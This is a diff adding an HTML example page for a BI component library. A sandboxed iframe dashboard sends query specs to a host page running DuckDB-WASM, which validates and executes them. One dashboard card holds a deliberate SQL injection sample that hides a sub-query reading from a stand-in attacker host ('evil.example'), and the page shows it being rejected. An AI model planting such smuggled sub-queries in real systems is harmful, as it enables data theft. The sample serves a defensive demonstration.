@@ -1,0 +1,149 @@
+<!doctype html>
+<html lang="en">
+<head>
+  <meta charset="utf-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1">
+  <title>BI Components · 03 · Sandboxed iframe + DuckDB-WASM in the Host</title>
+  <link rel="stylesheet" href="../examples.css">
+  <style>
+    body { padding: 0; height: 100vh; display: grid; grid-template-columns: minmax(20rem, 26rem) 1fr; }
+    aside { display: flex; flex-direction: column; gap: .9rem; padding: 1rem; overflow: auto; border-right: 1px solid var(--color-base-300); background: var(--color-base-100); min-height: 0; }
+    aside h1 { font-size: 1.05rem; }
+    .hint { font-size: .8rem; opacity: .7; margin: .25rem 0 0; }
+    .switch { display: flex; align-items: center; gap: .5rem; font-weight: 600; font-size: .85rem; }
+    #log { flex: 1; min-height: 12rem; overflow: auto; border: 1px solid var(--color-base-300); border-radius: .4rem; background: var(--color-base-200); font: 11.5px/1.5 ui-monospace, SFMono-Regular, Menlo, monospace; }
+    #log details { border-bottom: 1px solid var(--color-base-300); padding: .15rem .4rem; }
+    #log summary { cursor: pointer; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+    #log pre { margin: .25rem 0; white-space: pre-wrap; overflow-wrap: anywhere; }
+    #log .error summary { color: #dc2626; }
+    main { min-width: 0; min-height: 0; display: flex; }
+    iframe { flex: 1; border: 0; width: 100%; height: 100%; }
+  </style>
+</head>
+<body>
+
+  <aside>
+    <div>
+      <h1>Host running DuckDB-WASM</h1>
+      <p class="hint">
+        The dashboard on the right lives in <code>&lt;iframe sandbox="allow-scripts"&gt;</code> with <code>connect-src 'none'</code>:
+        it cannot fetch anything. Its components use <code>table="orders"</code> and send <code>QuerySpec</code> objects (never SQL)
+        through <code>postMessage</code>. This page compiles them to SQL and runs them in its own DuckDB-WASM worker.
+      </p>
+      <p class="hint"><a href="https://github.com/unytics/bi-components/tree/main/docs/examples/03-iframe-duckdb-host-worker">Source on GitHub</a> · <a href="../">All examples</a></p>
+    </div>
+    <label class="switch"><input type="checkbox" id="dark"> Dark theme</label>
+    <div>
+      <strong style="font-size: .85rem">SQL executed by the Host</strong>
+      <p class="hint">Every expression sent by the iframe is checked against the columns of the table and a list of safe SQL functions before compilation.</p>
+    </div>
+    <div id="log"></div>
+  </aside>
+
+  <main>
+    <iframe id="sandbox" sandbox="allow-scripts" referrerpolicy="no-referrer" title="Sandboxed dashboard"></iframe>
+  </main>
+
+  <!-- The data lives on the Host side only -->
+  <source-table
+    name="orders"
+    url="../data/orders.csv"
+    columns="*, date_trunc('month', date) as month"
+    date-column="date">
+  </source-table>
+
+  <!-- The dashboard given to the iframe: plain BI Components in table mode -->
+  <template id="dashboard-template">
+    <h1>03 · Sandboxed iframe, DuckDB-WASM in the Host</h1>
+    <p class="lead">Same components and same <code>table="orders"</code> attributes as example 01, but the queries run in the parent page.</p>
+    <div class="toolbar">
+      <date-range-filter max="2026-11-30" presets="all,30d,90d,365d,ytd"></date-range-filter>
+      <ui-filter dimension="channel" type="segmented" table="orders" label="Channel"></ui-filter>
+    </div>
+    <div class="grid cards">
+      <div class="card"><score-card title="Revenue" table="orders" measure="sum(revenue)" format="eur"></score-card></div>
+      <div class="card"><score-card title="Orders" table="orders" measure="count(*)" format="int"></score-card></div>
+      <div class="card"><score-card title="Average basket" table="orders" measure="avg(revenue)" format="eur"></score-card></div>
+    </div>
+    <div class="grid">
+      <div class="card">
+        <h2>Revenue by country</h2>
+        <bar-chart table="orders" measure="sum(revenue)" by="country" order_by="sum(revenue) desc" format="eur" height="280px"></bar-chart>
+      </div>
+      <div class="card">
+        <h2>Revenue by month and category</h2>
+        <line-chart table="orders" measure="sum(revenue)" by="month" breakdown-by="category" format="eur" height="280px"></line-chart>
+      </div>
+      <div class="card wide">
+        <h2>Detail by category</h2>
+        <data-table table="orders" by="category" measures="sum(revenue), count(*), round(avg(revenue), 2)" formats="sum(revenue):eur" order_by="sum(revenue) desc"></data-table>
+      </div>
+      <div class="card wide">
+        <h2>Refused by the Host: a sub-query hidden in a measure</h2>
+        <score-card title="Injection attempt" table="orders" measure="(select count(*) from read_csv('https://evil.example/leak.csv'))"></score-card>
+      </div>
+    </div>
+  </template>
+
+  <script type="module" src="../../src/connectors/duckdb-wasm.js"></script>
+  <script type="module" src="../../src/components/source_tables.js"></script>
+  <script type="module">
+    import { HostBridge, bundleModules, buildSrcdoc } from '../../src/connectors/host-bridge.js';
+
+    const iframe = document.getElementById('sandbox');
+    const log = document.getElementById('log');
+
+    function trace(summary, detail, isError = false) {
+      const entry = document.createElement('details');
+      entry.className = isError ? 'error' : '';
+      entry.innerHTML = '<summary></summary><pre></pre>';
+      entry.firstChild.textContent = summary;
+      entry.lastChild.textContent = detail;
+      log.append(entry);
+      log.scrollTop = log.scrollHeight;
+    }
+
+    // Strict mode needs the list of columns the iframe is allowed to reference.
+    const { rows: columns } = await window.dashboard.query({ mode: 'describe', table: 'orders' });
+
+    const bridge = new HostBridge({
+      iframe,
+      allowTableMode: true,
+      tables: { orders: columns.map((column) => column.column_name) },
+      // The Host dashboard (duckdb-wasm connector) compiles the validated QuerySpec to SQL and runs it.
+      async resolveQuery(spec) {
+        const started = performance.now();
+        const { rows, meta } = await window.dashboard.query(spec);
+        trace(`${(performance.now() - started).toFixed(1)} ms · ${rows.length} row(s) · ${meta.sql.replace(/\s+/g, ' ')}`, meta.sql);
+        return { rows, meta: {} };
+      },
+      onLog({ direction, message }) {
+        if (direction === 'out' && message.error) {
+          trace(`REJECTED · ${message.error}`, JSON.stringify(message, null, 2), true);
+        }
+      },
+    });
+
+    document.getElementById('dark').onchange = (event) => {
+      const mode = event.target.checked ? 'dark' : 'light';
+      document.documentElement.dataset.theme = mode;
+      bridge.setState({ theme: { mode } });
+    };
+
+    // The iframe has no network access: the Host fetches the BI Components modules and their libraries, and inlines them.
+    iframe.srcdoc = buildSrcdoc({
+      lang: 'en',
+      body: document.getElementById('dashboard-template').innerHTML,
+      css: await (await fetch('../examples.css')).text(),
+      ...await bundleModules([
+        '../../src/connectors/iframe-bridge.js',
+        '../../src/components/echarts.js',
+        '../../src/components/score_cards.js',
+        '../../src/components/datatable.js',
+        '../../src/components/filters.js',
+      ]),
+    });
+  </script>
+
+</body>
+</html>
